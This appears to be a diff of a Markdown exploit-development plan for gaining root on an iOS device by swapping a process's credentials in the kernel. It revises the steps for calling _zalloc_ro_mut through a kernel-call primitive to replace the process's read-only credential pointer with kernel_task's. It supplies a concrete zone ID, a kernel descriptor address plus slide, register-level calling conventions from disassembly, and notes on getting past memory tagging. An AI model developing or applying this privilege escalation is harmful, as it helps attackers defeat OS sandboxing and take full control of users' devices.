@@ -61,30 +61,47 @@ if (fd >= 0) { close(fd); unlink("/var/mobile/.sbx_test"); }
 
 Requires: kcall, _zalloc_ro_mut VA, ZONE_ID_PROC_RO
 
-```
-1. Resolve runtime zone_id for proc_ro zone:
-   - kread TPIDR_EL1-relative zone array
-   - Walk zone descriptors, match zone name "proc_ro"
-   - Record zone_id
+**ZONE_ID_PROC_RO = 0x26 (38)** — confirmed from kernelcache disassembly.
 
-2. Find kernel_task ucred:
+```
+1. Find kernel_task ucred:
    - Walk allproc to find pid 0 (kernel_task)
-   - kread: kernel_proc → proc_ro → ucred
+   - kread: kernel_proc → proc_ro → ucred (normalize with krw_norm_ptr)
+
+2. Pin thread to target CPU:
+   - thread_policy_set(THREAD_AFFINITY_POLICY) — no sandbox check
+   - Target CPU must own our proc_ro element's sub-zone partition
 
 3. kcall: _zalloc_ro_mut(
-     zone_id,           // ZONE_ID_PROC_RO
+     0x26,              // ZONE_ID_PROC_RO (confirmed)
      our_proc_ro,       // element pointer
-     off_proc_ro_p_ucred, // offset within element
-     ZRO_ATOMIC,        // atomic pointer replacement
-     &kernel_ucred,     // new value (pointer to kernel ucred)
-     8                  // size
+     1,                 // operation flags (from disassembly: all callers use w2=1)
+     descriptor_ptr,    // 0xfffffe0007eb22b8 + slide (zone-view descriptor)
    )
+   
+   NOTE: Callers pre-write the new ucred pointer at proc_ro+ucred_offset
+   BEFORE calling _zalloc_ro_mut. The function validates and commits.
+   So the full sequence is:
+   a. kwrite64(our_proc_ro + ucred_offset, kernel_ucred)  ← will MTE-fault?
+   b. kcall _zalloc_ro_mut(0x26, our_proc_ro, 1, descriptor)
+   
+   ALTERNATIVE: If direct kwrite to proc_ro MTE-faults, the kcall itself
+   does the STZG (tag-safe store). Need to understand how the function
+   receives the new value. May need to pass it on stack or in x4/x5.
 
 4. Verify: getuid() == 0
 ```
 
-**Zone ID resolution at runtime**: The zone metadata array is accessible via
-per-CPU data at TPIDR_EL1 + offset. Walk the array to find the zone whose
+**Internal calling convention** (from disassembly of 3 callers):
+- x0 = zone_id (0x26)
+- x1 = element pointer (proc_ro address, with correct MTE tag)
+- w2 = 1 (atomic/commit flag — all 3 main callers use this value)
+- x3 = zone-view descriptor (0xfffffe0007eb22b8 + slide, in __DATA_CONST)
+- Callers STR new value at element+offset BEFORE the BL
+- _zalloc_ro_mut validates bounds, authenticates zone descriptor (AUTDA),
+  then uses STZG to write with correct MTE tags
+
+**Per-CPU affinity**: The zone metadata array is accessible via
 name pointer matches "proc_ro".
 
 ### Option B: Credential borrow from launchd
